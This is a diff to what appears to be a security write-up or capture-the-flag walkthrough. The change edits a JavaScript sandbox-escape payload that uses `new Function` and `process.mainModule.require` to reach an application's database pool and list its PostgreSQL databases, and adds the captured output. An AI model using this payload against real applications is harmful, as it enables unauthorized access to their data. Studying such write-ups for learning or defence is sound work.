@@ -210,13 +210,22 @@ await promise.catch(async (e) => {
   const getPool = new Function("return process.mainModule.require('/app/src/db.js')")
  
   const pool = getPool()
-  const result = await pool.query("DB QUERY")
+  const result = await pool.query("SELECT datname FROM pg_database;")
  
-  log(JSON.stringify(result.rows)) // make output a little nicer
+  log(JSON.stringify(result.rows))
 })
 ```
 
 Now using what i know of the connection string and the database pools i can craft a new payload with the help of AI
+
+```python
+✓ Success
+
+--- Logs ---
+[{"datname":"postgres"},{"datname":"taskflow"},{"datname":"template1"},{"datname":"template0"}]
+```
+
+Ill dump the database names
 
 
 
